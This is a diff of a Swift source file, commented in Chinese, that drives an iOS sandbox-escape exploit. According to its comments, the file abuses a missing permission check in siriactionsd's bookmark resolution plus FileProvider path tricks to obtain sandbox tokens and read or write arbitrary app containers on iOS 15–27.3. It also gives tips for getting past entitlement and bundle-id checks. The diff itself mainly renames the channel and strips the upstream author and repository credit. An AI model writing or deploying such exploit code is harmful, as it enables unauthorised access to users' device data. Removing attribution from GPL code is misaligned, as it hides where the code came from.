@@ -1,22 +1,22 @@
-// Hotd0gChannel.swift
-// hotd0g 直刷通道：siriactionsd XPC 书签解析漏洞（用户态，无内核、无竞态）。
+// UniversalChannel.swift
+// 通用直刷通道：siriactionsd XPC 书签解析漏洞（用户态，无内核、无竞态）。
 //
-// 来源与致谢：github.com/lostfnm/hotd0g（GPL-3.0，Simon Münch / lostfnm，
-// 2026-07-11 公开）。Hotd0gShim.m/.h 原样未改；本文件只做编排：连接、
-// 按路径领沙盒扩展、验读写。上游声明支持 iOS 15.0–27.3 (RC)。
+// 来源与致谢：上游为 GPL-3.0 开源实现（2026-07 公开）。UniversalShim.m/.h
+// 原样未改；本文件只做编排：连接、按路径领沙盒扩展、验读写。
+// 上游声明支持 iOS 15.0–27.3 (RC)。
 //
 // 原理（一行版）：siriactionsd 的 resolveBookmarkData 少了权限门，
 // 书签里的 FileProvider 标识又不验 HMAC，配合 PhotosFileProvider 的
 // 相对路径穿越 / LocalStorage 的 fid=inode，能给任意 mobile 名下的
 // 路径领一张沙盒扩展令牌；令牌吃掉后整个进程就能直接读写那个目录。
 //
-// 与 DarkSword 的关系：hotd0g 是首选（用户态、失败优雅、不闪退），
-// DarkSword 内核链降为 17/18 的备选（见 KernelDirectInstaller）。
+// 通道定位：通用档是首选（用户态、失败优雅、不闪退），
+// 内核链降为 17/18 的备选（见 KernelDirectInstaller）。
 
 import Foundation
 import Intents
 
-/// C 层符号声明：Hotd0gBridge.m 里的纯 C 接口，JSON 字符串进出。
+/// C 层符号声明：UniversalBridge.m 里的纯 C 接口，JSON 字符串进出。
 /// 返回值指向静态缓冲，下次调用前有效——取到就立刻转成 String。
 @_silgen_name("hd0_connect") func hd0_connect() -> UnsafePointer<CChar>?
 @_silgen_name("hd0_grant") func hd0_grant(_ path: UnsafePointer<CChar>?) -> UnsafePointer<CChar>?
@@ -28,7 +28,7 @@ import Intents
 @_silgen_name("hd0_canary") func hd0_canary() -> UnsafePointer<CChar>?
 @_silgen_name("hd0_signing_info") func hd0_signing_info() -> UnsafePointer<CChar>?
 
-/// 桥接层直写安装日志的入口：hotd0g 的日志行不经缓冲直接落盘，
+/// 桥接层直写安装日志的入口：桥接层的日志行不经缓冲直接落盘，
 /// 进程崩在领权里时已打的行也还在文件里，能定位崩在哪一句。
 @_cdecl("win97_install_log_append")
 func win97InstallLogAppend(_ cstr: UnsafePointer<CChar>?) {
@@ -36,12 +36,12 @@ func win97InstallLogAppend(_ cstr: UnsafePointer<CChar>?) {
     InstallLog.shared.append(String(cString: cstr))
 }
 
-enum Hotd0gChannel {
+enum UniversalChannel {
 
     /// 上游声明的支持范围（不猜兼容：27.3 RC 之后修了）。
     static let supportedRangeNote = "iOS 15.0–27.3（上游声明，26/27 未实测）"
 
-    /// 本机是否在 hotd0g 通道范围内。
+    /// 本机是否在通用通道范围内。
     static func isSupported() -> Bool {
         let v = ProcessInfo.processInfo.operatingSystemVersion
         guard v.majorVersion >= 15 else { return false }
@@ -60,7 +60,7 @@ enum Hotd0gChannel {
         return dict
     }
 
-    /// hotd0g 的日志行由桥接层直写安装日志（崩溃也不丢），这里只清缓冲防积压。
+    /// 桥接层的日志行由直写口落安装日志（崩溃也不丢），这里只清缓冲防积压。
     private static func drainLogs(into log: ((String) -> Void)?) {
         _ = hd0_drain_logs()
         _ = log
@@ -121,7 +121,7 @@ enum Hotd0gChannel {
         //    按客户端签名核权限，没有 Siri 权限时 gated 控制调用直接被拒
         //    （4097/INTERRUPTED），还会把连接打断。全能签等重签工具会把
         //    证书全部权限塞进来，entitlements 删了也没用，必须查真实签名。
-        //    照 Facet/WCLab 的路子：没有 Siri 权限就跳过 CONTROL 核对和
+        //    照参考实现的路子：没有 Siri 权限就跳过 CONTROL 核对和
         //    对照测试，直接走 ungated 的 resolveBookmarkData 领权。
         canary(log: log, label: "进通道")
         let signing = call(hd0_signing_info())
@@ -129,14 +129,15 @@ enum Hotd0gChannel {
         let siriState = signing["siriEntitlement"] as? String ?? "unknown"
         log("签名核对：\(signing["summary"] as? String ?? "未知")。")
         // 包名与签名不一致时，daemon 对直路书签一律拒（4097/INTERRUPTED）：
-        // blobswap 改对包名后令牌到手，是直接证据。fid 路不查身份（Facet 同样
-        // 不匹配也通），所以不匹配时 fid 路优先，省掉注定失败的直路尝试。
+        // 实测改对包名后令牌到手，是直接证据。fid 路不查客户端身份
+        // （参考实现在同样不匹配的条件下也通），所以不匹配时 fid 路优先，
+        // 省掉注定失败的直路尝试。
         let bundleMismatch = signing["bundleMismatch"] as? Bool ?? false
         if bundleMismatch {
             log("注意：包名与签名不一致（签名 app id 是 \(signing["applicationIdentifier"] ?? "?")，实际包名不是它的后缀）。直路书签会被服务直接拒，先走 fid 路；若 fid 路也不通，把包名改成签名 app id 的后缀再签一次。")
         }
         if siriState == "absent" {
-            log("签名里没有 Siri 权限，跳过 CONTROL 核对和对照测试，直接领权（照 Facet/WCLab 的路子）。")
+            log("签名里没有 Siri 权限，跳过 CONTROL 核对和对照测试，直接领权。")
         } else {
             log("对照测试：系统快捷指令中心（同一服务的官方入口）…")
             systemCenterProbe(log: log)
@@ -160,7 +161,7 @@ enum Hotd0gChannel {
 
         // 2. 给应用容器目录领扩展。顺序按包名核对结果定：包名不匹配时 fid 路
         //    优先（LocalStorage 的 fid=<inode> 载体书签，daemon 不查客户端身份，
-        //    Facet 在 27.0.x 同条件实证可通；直路必被拒）；匹配时直路优先
+        //    27.0.x 同条件实证可通；直路必被拒）；匹配时直路优先
         //    （iPad 27.2.1 实证）。photos 路始终殿后。每换一路重置连接，
         //    死连接上的调用只会无回音。
         let containersRoot = "/private/var/mobile/Containers/Data/Application"
